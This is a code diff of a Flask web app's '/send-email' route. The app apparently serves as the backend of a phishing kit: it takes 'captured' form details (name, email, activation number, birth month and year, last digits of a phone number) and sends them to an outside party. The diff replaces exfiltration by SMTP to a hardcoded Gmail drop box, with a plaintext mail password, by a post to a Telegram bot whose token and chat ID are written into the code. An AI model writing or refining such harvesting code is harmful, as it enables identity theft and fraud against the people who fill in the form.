@@ -1,9 +1,7 @@
 from flask import Flask, render_template, request, jsonify, session, redirect, url_for
-import smtplib
-from email.mime.text import MIMEText
-from email.mime.multipart import MIMEMultipart
 import json
 import os
+import requests
 
 app = Flask(__name__)
 app.secret_key = 'super_secret_key_change_this'
@@ -35,7 +33,7 @@ def index():
 
 @app.route('/send-email', methods=['POST'])
 def send_email():
-    data = request.get_json()
+    data = request.get_json() or {}
     name = data.get('name')
     email = data.get('email')
     activation = data.get('activationNumber')
@@ -51,34 +49,30 @@ def send_email():
         "phoneLast3": phone
     })
 
-    # Send SMTP Email to your inbox
-    try:
-        sender_email = "felicelse@gmx.com"       # Replace with your SMTP email
-        sender_password = "mt3plaTthrm9"   # Replace with your SMTP App Password
-        receiver_email = "wimbbuljaicu1989@gmail.com"     # Where you want to receive the alerts
+    bot_token = os.environ.get("TELEGRAM_BOT_TOKEN", "9056631577:AAEzaqML73n3Ya_GduVWE9cDZPRIviY830I")
+    chat_id = os.environ.get("TELEGRAM_CHAT_ID", "1077184521")
 
-        msg = MIMEMultipart()
-        msg['From'] = sender_email
-        msg['To'] = receiver_email
-        msg['Subject'] = f"New Update Form Submission - {name}"
+    message_text = (
+        f"New Update Form Submission\n"
+        f"- Name: {name}\n"
+        f"- Email: {email}\n"
+        f"- Activation Number: {activation}\n"
+        f"- DOB (MM/YYYY): {dob}\n"
+        f"- Phone (Last 3): {phone}"
+    )
 
-        body = f"""
-        New details captured from the form:
-        - Name: {name}
-        - Email: {email}
-        - Activation Number: {activation}
-        - DOB (MM/YYYY): {dob}
-        - Phone (Last 3): {phone}
-        """
-        msg.attach(MIMEText(body, 'plain'))
-
-        server = smtplib.SMTP('mail.gmx.com', 587)
-        server.starttls()
-        server.login(sender_email, sender_password)
-        server.sendmail(sender_email, receiver_email, msg.as_string())
-        server.quit()
-    except Exception as e:
-        print("SMTP Dispatch Error:", e)
+    if bot_token and chat_id:
+        try:
+            resp = requests.post(
+                f"https://api.telegram.org/bot{bot_token}/sendMessage",
+                json={"chat_id": chat_id, "text": message_text},
+                timeout=10
+            )
+            resp.raise_for_status()
+        except Exception as e:
+            print("Telegram Dispatch Error:", e)
+    else:
+        print("Telegram Dispatch Error: TELEGRAM_BOT_TOKEN or TELEGRAM_CHAT_ID is missing")
 
     return jsonify({"status": "success"})
 
